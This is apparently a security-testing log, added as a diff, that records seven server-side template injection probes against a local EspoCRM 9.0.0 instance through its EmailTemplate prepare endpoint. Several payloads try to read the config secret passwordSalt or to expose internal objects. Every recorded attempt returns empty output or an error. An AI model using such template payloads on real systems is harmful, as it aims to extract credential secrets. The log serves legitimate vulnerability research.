@@ -1,0 +1,60 @@
+L5 - SSTI probe via EmailTemplate prepare (Htmlizer/LightnCandy). Local test lab only. Captured 2026-12-01 10:29 UTC.
+Target: EspoCRM 9.0.0 (commit edc39c2), http://localhost:8080. Parent: Account 6b0a296f97a2adb5d (Test Company 2).
+Route: POST /api/v1/EmailTemplate/:id/prepare -> Tools/EmailTemplate/Processor.php:164-177 runs Htmlizer->render only when a parent is set.
+Context objects injected by Htmlizer: __config,__entityManager,__injectableFactory,... (Htmlizer.php:149-157). LightnCandy flags: see L5-lightncandy-flags.txt (FLAG_PROPERTY/FLAG_METHOD off).
+SECURITY: this file was passed through an in-container redactor; any real config secret is shown only as 'LEAKED: <redacted, N chars>'.
+
+################ Probe p1 : {{name}}
+EmailTemplate id: 6b0ea19ef208005c7
+POST /api/v1/EmailTemplate/6b0ea19ef208005c7/prepare  {parentType:Account,parentId:6b0a296f97a2adb5d}
+http_code=200
+status: HTTP/1.1 200 OK
+rendered body field (verbatim; redaction applied to the whole file afterwards):
+'<p>L5-p1 START|Test Company 2|END</p>'
+
+################ Probe p2 : {{__entityType}}
+EmailTemplate id: 6b0ea1a010030050c
+POST /api/v1/EmailTemplate/6b0ea1a010030050c/prepare  {parentType:Account,parentId:6b0a296f97a2adb5d}
+http_code=200
+status: HTTP/1.1 200 OK
+rendered body field (verbatim; redaction applied to the whole file afterwards):
+'<p>L5-p2 START|Account|END</p>'
+
+################ Probe p3 : {{__config}}
+EmailTemplate id: 6b0ea1a1160cee355
+POST /api/v1/EmailTemplate/6b0ea1a1160cee355/prepare  {parentType:Account,parentId:6b0a296f97a2adb5d}
+http_code=500
+status: HTTP/1.1 500 Internal Server Error
+rendered body field (verbatim; redaction applied to the whole file afterwards):
+<!doctype html><html lang="en">    <head>        <meta charset="utf-8">        <meta name="viewport" content="width=device-width, initial-scale=1">        <title>Slim Application Error</title>        <style>            body{margin:0;padding:30px;font:12px/1.5 Helvetica,Arial,Verdana,sans-serif}            h1{margin:0;font-size:48px;font-weight:normal;line-height:48px}            strong{display:inline-block;width:65px}        </style>    </head>    <body>        <h1>Slim Application Error</h1>        <div><p>A website error has occurred. Sorry for the temporary inconvenience.</p></div>        <a href="#" onclick="window.history.go(-1)">Go Back</a>    </body></html>
+################ Probe p4 : {{__config.passwordSalt}}
+EmailTemplate id: 6b0ea1a24d5746f3a
+POST /api/v1/EmailTemplate/6b0ea1a24d5746f3a/prepare  {parentType:Account,parentId:6b0a296f97a2adb5d}
+http_code=200
+status: HTTP/1.1 200 OK
+rendered body field (verbatim; redaction applied to the whole file afterwards):
+'<p>L5-p4 START||END</p>'
+
+################ Probe p5 : {{__config.get 'passwordSalt'}}
+EmailTemplate id: 6b0ea1a35cb96b536
+POST /api/v1/EmailTemplate/6b0ea1a35cb96b536/prepare  {parentType:Account,parentId:6b0a296f97a2adb5d}
+http_code=200
+status: HTTP/1.1 200 OK
+rendered body field (verbatim; redaction applied to the whole file afterwards):
+'<p>L5-p5 START||END</p>'
+
+################ Probe p6 : {{__entityManager}}
+EmailTemplate id: 6b0ea1a466ab44f10
+POST /api/v1/EmailTemplate/6b0ea1a466ab44f10/prepare  {parentType:Account,parentId:6b0a296f97a2adb5d}
+http_code=500
+status: HTTP/1.1 500 Internal Server Error
+rendered body field (verbatim; redaction applied to the whole file afterwards):
+<!doctype html><html lang="en">    <head>        <meta charset="utf-8">        <meta name="viewport" content="width=device-width, initial-scale=1">        <title>Slim Application Error</title>        <style>            body{margin:0;padding:30px;font:12px/1.5 Helvetica,Arial,Verdana,sans-serif}            h1{margin:0;font-size:48px;font-weight:normal;line-height:48px}            strong{display:inline-block;width:65px}        </style>    </head>    <body>        <h1>Slim Application Error</h1>        <div><p>A website error has occurred. Sorry for the temporary inconvenience.</p></div>        <a href="#" onclick="window.history.go(-1)">Go Back</a>    </body></html>
+################ Probe p7 : {{lookup __config 'passwordSalt'}}
+EmailTemplate id: 6b0ea1a56b6a0fce4
+POST /api/v1/EmailTemplate/6b0ea1a56b6a0fce4/prepare  {parentType:Account,parentId:6b0a296f97a2adb5d}
+http_code=200
+status: HTTP/1.1 200 OK
+rendered body field (verbatim; redaction applied to the whole file afterwards):
+'<p>L5-p7 START||END</p>'
+
